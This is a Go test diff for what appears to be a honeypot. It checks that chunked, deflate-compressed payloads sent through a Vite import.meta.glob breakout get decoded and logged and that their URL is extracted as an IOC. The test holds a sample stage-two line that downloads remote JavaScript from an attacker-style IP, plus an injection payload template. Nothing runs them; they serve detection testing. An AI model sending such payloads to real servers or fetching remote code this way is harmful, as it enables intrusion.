@@ -126,6 +126,56 @@ func TestViteURIIntel(t *testing.T) {
 	}
 }
 
+// An upload in chunks (globalThis._pc) that joins to the base64url of a whole deflate stream of
+// text is inflated as text and logged (payload_decoded, api chunks) once, at its last chunk, with
+// its IOCs; nothing runs it.
+func TestViteChunkIntel(t *testing.T) {
+	p, err := LoadPersona("../../personas/brindlewood/persona.yaml", "../../plugins")
+	if err != nil {
+		t.Fatal(err)
+	}
+	var log intelLog
+	s := NewServer(p, NewTelemetry(&log))
+	s.Pool, s.NoDelay = pool, true
+	s.T.IOC, _ = LoadIOCs("", p)
+	stage2 := `require("https").get("http://198.51.100.88:8443/i.js",r=>r.pipe(process.stdout))`
+	z := base64.RawURLEncoding.EncodeToString(rawDeflate([]byte(stage2)))
+	put := func(js string) string {
+		return viteBreakout("import.meta.glob('/*',{[Function`" + js + "```]:1})")
+	}
+	last := put(`globalThis._pc[1]="` + z[len(z)/2:] + `";return"C1"`)
+	evs := viteEvents(t, s, &log, put(`globalThis._pc=[];globalThis._pc[0]="`+z[:len(z)/2]+`";return"C0"`), last, last)
+	served, logged := 0, []int{}
+	ioc := false
+	for _, ev := range evs {
+		switch ev["event"] {
+		case "vite":
+			served++
+		case "payload_decoded":
+			if ev["api"] == "chunks" {
+				logged = append(logged, served)
+				if l := ev["layers"].([]any); l[0] != stage2 {
+					t.Errorf("chunk text: %q", l)
+				}
+			}
+		case "ioc":
+			ioc = ioc || ev["kind"] == "url" && ev["value"] == "http://198.51.100.88:8443/"
+		}
+	}
+	if !slices.Equal(logged, []int{1}) {
+		t.Errorf("chunks logged after requests %v, want after the first only (at the second)", logged)
+	}
+	if !ioc {
+		t.Error("no url IOC from the chunk text")
+	}
+	if b, ok := unbase64(z); !ok || !bytes.Equal(b, rawDeflate([]byte(stage2))) {
+		t.Error("unbase64")
+	}
+	if _, ok := unbase64("not base64 at all, no"); ok {
+		t.Error("unbase64 of text")
+	}
+}
+
 // postRaw posts body to path on a raw engine's listener of s (vite, rules) and reads the reply.
 func postRaw(t *testing.T, s *Server, engine, path string, body []byte) {
 	t.Helper()
